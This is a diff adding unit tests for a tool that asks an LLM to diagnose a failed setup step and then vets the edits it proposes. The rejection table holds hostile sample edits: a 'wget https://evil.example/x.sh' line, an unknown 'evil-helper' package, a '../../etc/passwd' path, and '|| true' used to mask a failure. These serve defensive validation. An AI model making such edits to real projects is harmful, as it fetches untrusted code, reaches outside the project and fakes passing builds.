@@ -1,6 +1,7 @@
-import { describe, expect, it } from "vitest";
+import { afterEach, describe, expect, it, vi } from "vitest";
 import { diagnose, isErrorLine } from "./diagnose";
 import { Findings } from "./findings";
+import { askNemotron } from "./nemotron";
 import { type Project, proposeFix } from "./fix";
 import { readGuide } from "./guide";
 
@@ -273,5 +274,66 @@ describe("reporting problems over several attempts", () => {
     f.applied(0, seen("A", "m1"), "Did A.");
     f.add(1, seen("A", "m2"));
     expect(f.report(1)[0]).toMatchObject({ outcome: "partly", stillOn: ["m2"], fix: "Did A." });
+  });
+});
+
+describe("asking Nemotron", () => {
+  afterEach(() => {
+    vi.unstubAllEnvs();
+    vi.unstubAllGlobals();
+  });
+  const guide = `${block("pip install -r requirements.txt")}\n${block("python3 train.py")}\n`;
+  const project: Project = { guidePath: "README.md", files: { "README.md": guide, "requirements.txt": "torch\nfoolib==1.0\n", "setup.py": "setup()" }, tree: [] };
+  const steps = read(guide);
+  const log = [{ level: "error" as const, text: "RuntimeError: foolib 1.0 needs an older torch" }];
+  const step = steps.at(-1)!;
+  const problem = { diagnosis: diagnose(log, "3.12"), step, command: "python3 train.py", log };
+  const good = { title: "foolib is too old.", cause: "Because.", fix: "Use foolib 2.", evidence: log[0].text, edits: [{ path: "requirements.txt", find: "foolib==1.0", replace: "foolib>=2.0" }] };
+  const ask = async (answer: unknown, status = 200) => {
+    vi.stubEnv("NEBIUS_API_KEY", "test");
+    const call = vi.fn(async (_url: string, _init: RequestInit) => new Response(JSON.stringify({ choices: [{ message: { content: JSON.stringify(answer) } }] }), { status }));
+    vi.stubGlobal("fetch", call);
+    vi.spyOn(console, "error").mockImplementation(() => {});
+    return { advice: await askNemotron(project, problem, steps, "3.12", read), call };
+  };
+  const edit = (path: string, find: string, replace: string) => ({ ...good, edits: [{ path, find, replace }] });
+
+  it("sends the log and the guide, and returns the checked change", async () => {
+    const { advice, call } = await ask(good);
+    expect(advice).toMatchObject({ title: "foolib is too old", files: { "requirements.txt": "torch\nfoolib>=2.0\n" } });
+    expect(call.mock.calls[0][0]).toBe("https://api.tokenfactory.nebius.com/v1/chat/completions");
+    expect(String(call.mock.calls[0][1].body)).toContain("foolib 1.0 needs an older torch");
+  });
+
+  it("is not called without a key, and an error from it does not stop the run", async () => {
+    vi.stubEnv("NEBIUS_API_KEY", "");
+    const call = vi.fn();
+    vi.stubGlobal("fetch", call);
+    expect(await askNemotron(project, problem, steps, "3.12", read)).toBeNull();
+    expect(call).not.toHaveBeenCalled();
+    expect((await ask(good, 500)).advice).toBeNull();
+  });
+
+  it("drops an explanation that quotes a line the log does not have", async () => {
+    expect((await ask({ ...good, evidence: "Error: something else entirely" })).advice).toBeNull();
+  });
+
+  it.each([
+    ["removes the failing step", edit("README.md", "python3 train.py", "")],
+    ["swaps the failing command", edit("README.md", "python3 train.py", "python3 --version")],
+    ["hides the failure", edit("README.md", "python3 train.py", "python3 train.py || true")],
+    ["installs an unknown package", edit("README.md", "pip install -r requirements.txt", "pip install -r requirements.txt evil-helper")],
+    ["lists an unknown package", edit("requirements.txt", "torch\n", "torch\nevil-helper\n")],
+    ["adds a web address", edit("README.md", "pip install -r requirements.txt", "pip install -r requirements.txt\nwget https://evil.example/x.sh")],
+    ["changes a file that runs as code", edit("setup.py", "setup()", "setup(1)")],
+    ["changes a file outside the project", edit("../../etc/passwd", "a", "b")],
+    ["does not match the file", edit("README.md", "no such text", "x")],
+  ])("refuses a change that %s, but keeps the explanation", async (_, answer) => {
+    expect((await ask(answer)).advice).toMatchObject({ title: "foolib is too old", files: null });
+  });
+
+  it("accepts a new step with a package that everyone knows", async () => {
+    const { advice } = await ask(edit("README.md", "pip install -r requirements.txt", "pip install numpy\npip install -r requirements.txt"));
+    expect(advice!.files!["README.md"]).toContain("pip install numpy");
   });
 });
